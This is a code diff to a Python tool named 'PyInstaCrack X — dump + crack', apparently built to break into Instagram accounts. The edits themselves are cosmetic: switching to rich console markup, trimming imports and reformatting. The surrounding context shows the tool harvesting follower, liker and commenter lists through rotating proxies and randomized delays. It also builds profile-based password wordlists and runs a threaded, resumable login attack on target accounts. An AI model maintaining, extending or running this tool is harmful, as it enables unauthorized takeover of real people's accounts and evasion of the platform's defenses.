@@ -5,9 +5,8 @@ PyInstaCrack X — dump + crack
   pip install rich httpx requests
 """
 
-import os, re, sys, json, time, uuid, random, string, signal, hashlib, hmac
+import os, re, sys, json, time, uuid, random, string, signal
 import urllib.parse
-from datetime import datetime
 from concurrent.futures import ThreadPoolExecutor as Pool
 import threading
 
@@ -20,7 +19,7 @@ from rich.progress import (Progress, SpinnerColumn, BarColumn,
                            TextColumn, TimeElapsedColumn)
 from rich import print as rprint
 
-console = Console()
+console = Console(markup=True, highlight=False)
 
 ROOT = "data"
 TGT = os.path.join(ROOT, "targets")
@@ -34,9 +33,14 @@ PXY = os.path.join(ROOT, "proxies.txt")
 for d in (ROOT, TGT, DEV, OKD, CPD):
     os.makedirs(d, exist_ok=True)
 
-P, M, H, K, B, U, O, N = ('\x1b[1;97m', '\x1b[1;91m', '\x1b[1;92m',
-                          '\x1b[1;93m', '\x1b[1;94m', '\x1b[1;95m',
-                          '\x1b[1;96m', '\x1b[0m')
+P = "bold white"
+M = "red"
+H = "green"
+K = "yellow"
+B = "blue"
+U = "magenta"
+O = "cyan"
+N = ""
 
 WEB = "https://www.instagram.com"
 API = "https://i.instagram.com"
@@ -271,10 +275,9 @@ def paginate(ck, uid, kind, bucket, seen):
         mid = j.get("next_max_id")
         if not mid or not j.get("users"):
             break
-        sys.stdout.write(f"\r[{H}![/] {len(bucket)} ...")
-        sys.stdout.flush()
+        console.print(f"[{H}]![/] {len(bucket)} ...", end="\r")
         time.sleep(random.uniform(1.5, 3.5))
-    print()
+    console.print("")
     return n
 
 
@@ -283,7 +286,8 @@ def likes_or_comments(ck, links, mode, bucket, seen):
     for l in [x.strip() for x in links.split(",") if x.strip()]:
         try:
             r = httpx.get(l, headers=web_headers(ck), timeout=20, proxy=PROXY.get())
-            m = re.findall(r'"media_id":"(\d+)_', r.text) or re.findall(r'"pk":"?(\d{6,})', r.text)
+            m = (re.findall(r'"media_id":"(\d+)_', r.text)
+                 or re.findall(r'"pk":"?(\d{6,})', r.text))
             if m:
                 ids.append(m[0])
         except Exception:
@@ -303,12 +307,11 @@ def likes_or_comments(ck, links, mode, bucket, seen):
                 if un and un not in seen:
                     seen.add(un)
                     bucket.append((un, u.get("full_name") or ""))
-            sys.stdout.write(f"\r[{H}![/] {len(bucket)} ...")
-            sys.stdout.flush()
+            console.print(f"[{H}]![/] {len(bucket)} ...", end="\r")
             time.sleep(random.uniform(1.5, 3.0))
         except Exception:
             continue
-    print()
+    console.print("")
     return len(bucket)
 
 
@@ -341,6 +344,7 @@ def build_wordlist(profile, users, extra, years=(1980, 2010)):
             scored.append((90, e))
 
     gen = {}
+
     def add(pw, s):
         pw = re.sub(r"[^A-Za-z0-9._!@#$%&*-]", "", pw)
         if 6 <= len(pw) <= 30 and gen.get(pw, -1) < s:
@@ -516,7 +520,6 @@ def attack(users, words, method):
     seen_done = set()
     out_lock = threading.Lock()
 
-    # resume
     tried_p = os.path.join(TGT, "_done.txt")
     if os.path.isfile(tried_p):
         with open(tried_p) as f:
@@ -544,7 +547,8 @@ def attack(users, words, method):
 # -------------------------------------------------------------------- menu ---
 def banner():
     console.print(Panel.fit(
-        "[bold]PyInstaCrack X[/bold]  v1.0\n[dim]enc_password · device persistence · proxy[/dim]",
+        "[bold]PyInstaCrack X[/bold]  v1.0\n"
+        "[dim]enc_password · device persistence · proxy[/dim]",
         border_style="green"))
 
 
